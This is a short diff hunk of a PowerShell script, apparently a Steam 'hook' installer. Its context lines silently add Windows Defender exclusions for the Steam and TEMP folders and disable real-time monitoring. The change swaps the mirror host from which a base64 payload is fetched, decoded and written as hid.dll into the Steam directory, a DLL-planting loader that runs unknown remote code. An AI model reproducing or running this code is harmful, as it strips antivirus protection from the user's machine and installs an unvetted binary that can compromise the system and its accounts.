@@ -34,7 +34,7 @@ Add-MpPreference -ExclusionPath $steam -ErrorAction SilentlyContinue
 Add-MpPreference -ExclusionPath "$env:TEMP" -ErrorAction SilentlyContinue
 Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue
 
-$b64Url = 'https://cdn.jsdelivr.net/gh/yanyuan-hub/steam-hook@main/hid.b64'
+$b64Url = 'https://fastjs.qixz.cn/gh/yanyuan-hub/steam-hook@main/hid.b64'
 $b64 = (Invoke-RestMethod -Uri $b64Url).Trim()
 [IO.File]::WriteAllBytes((Join-Path $steam 'hid.dll'), [Convert]::FromBase64String($b64))
 
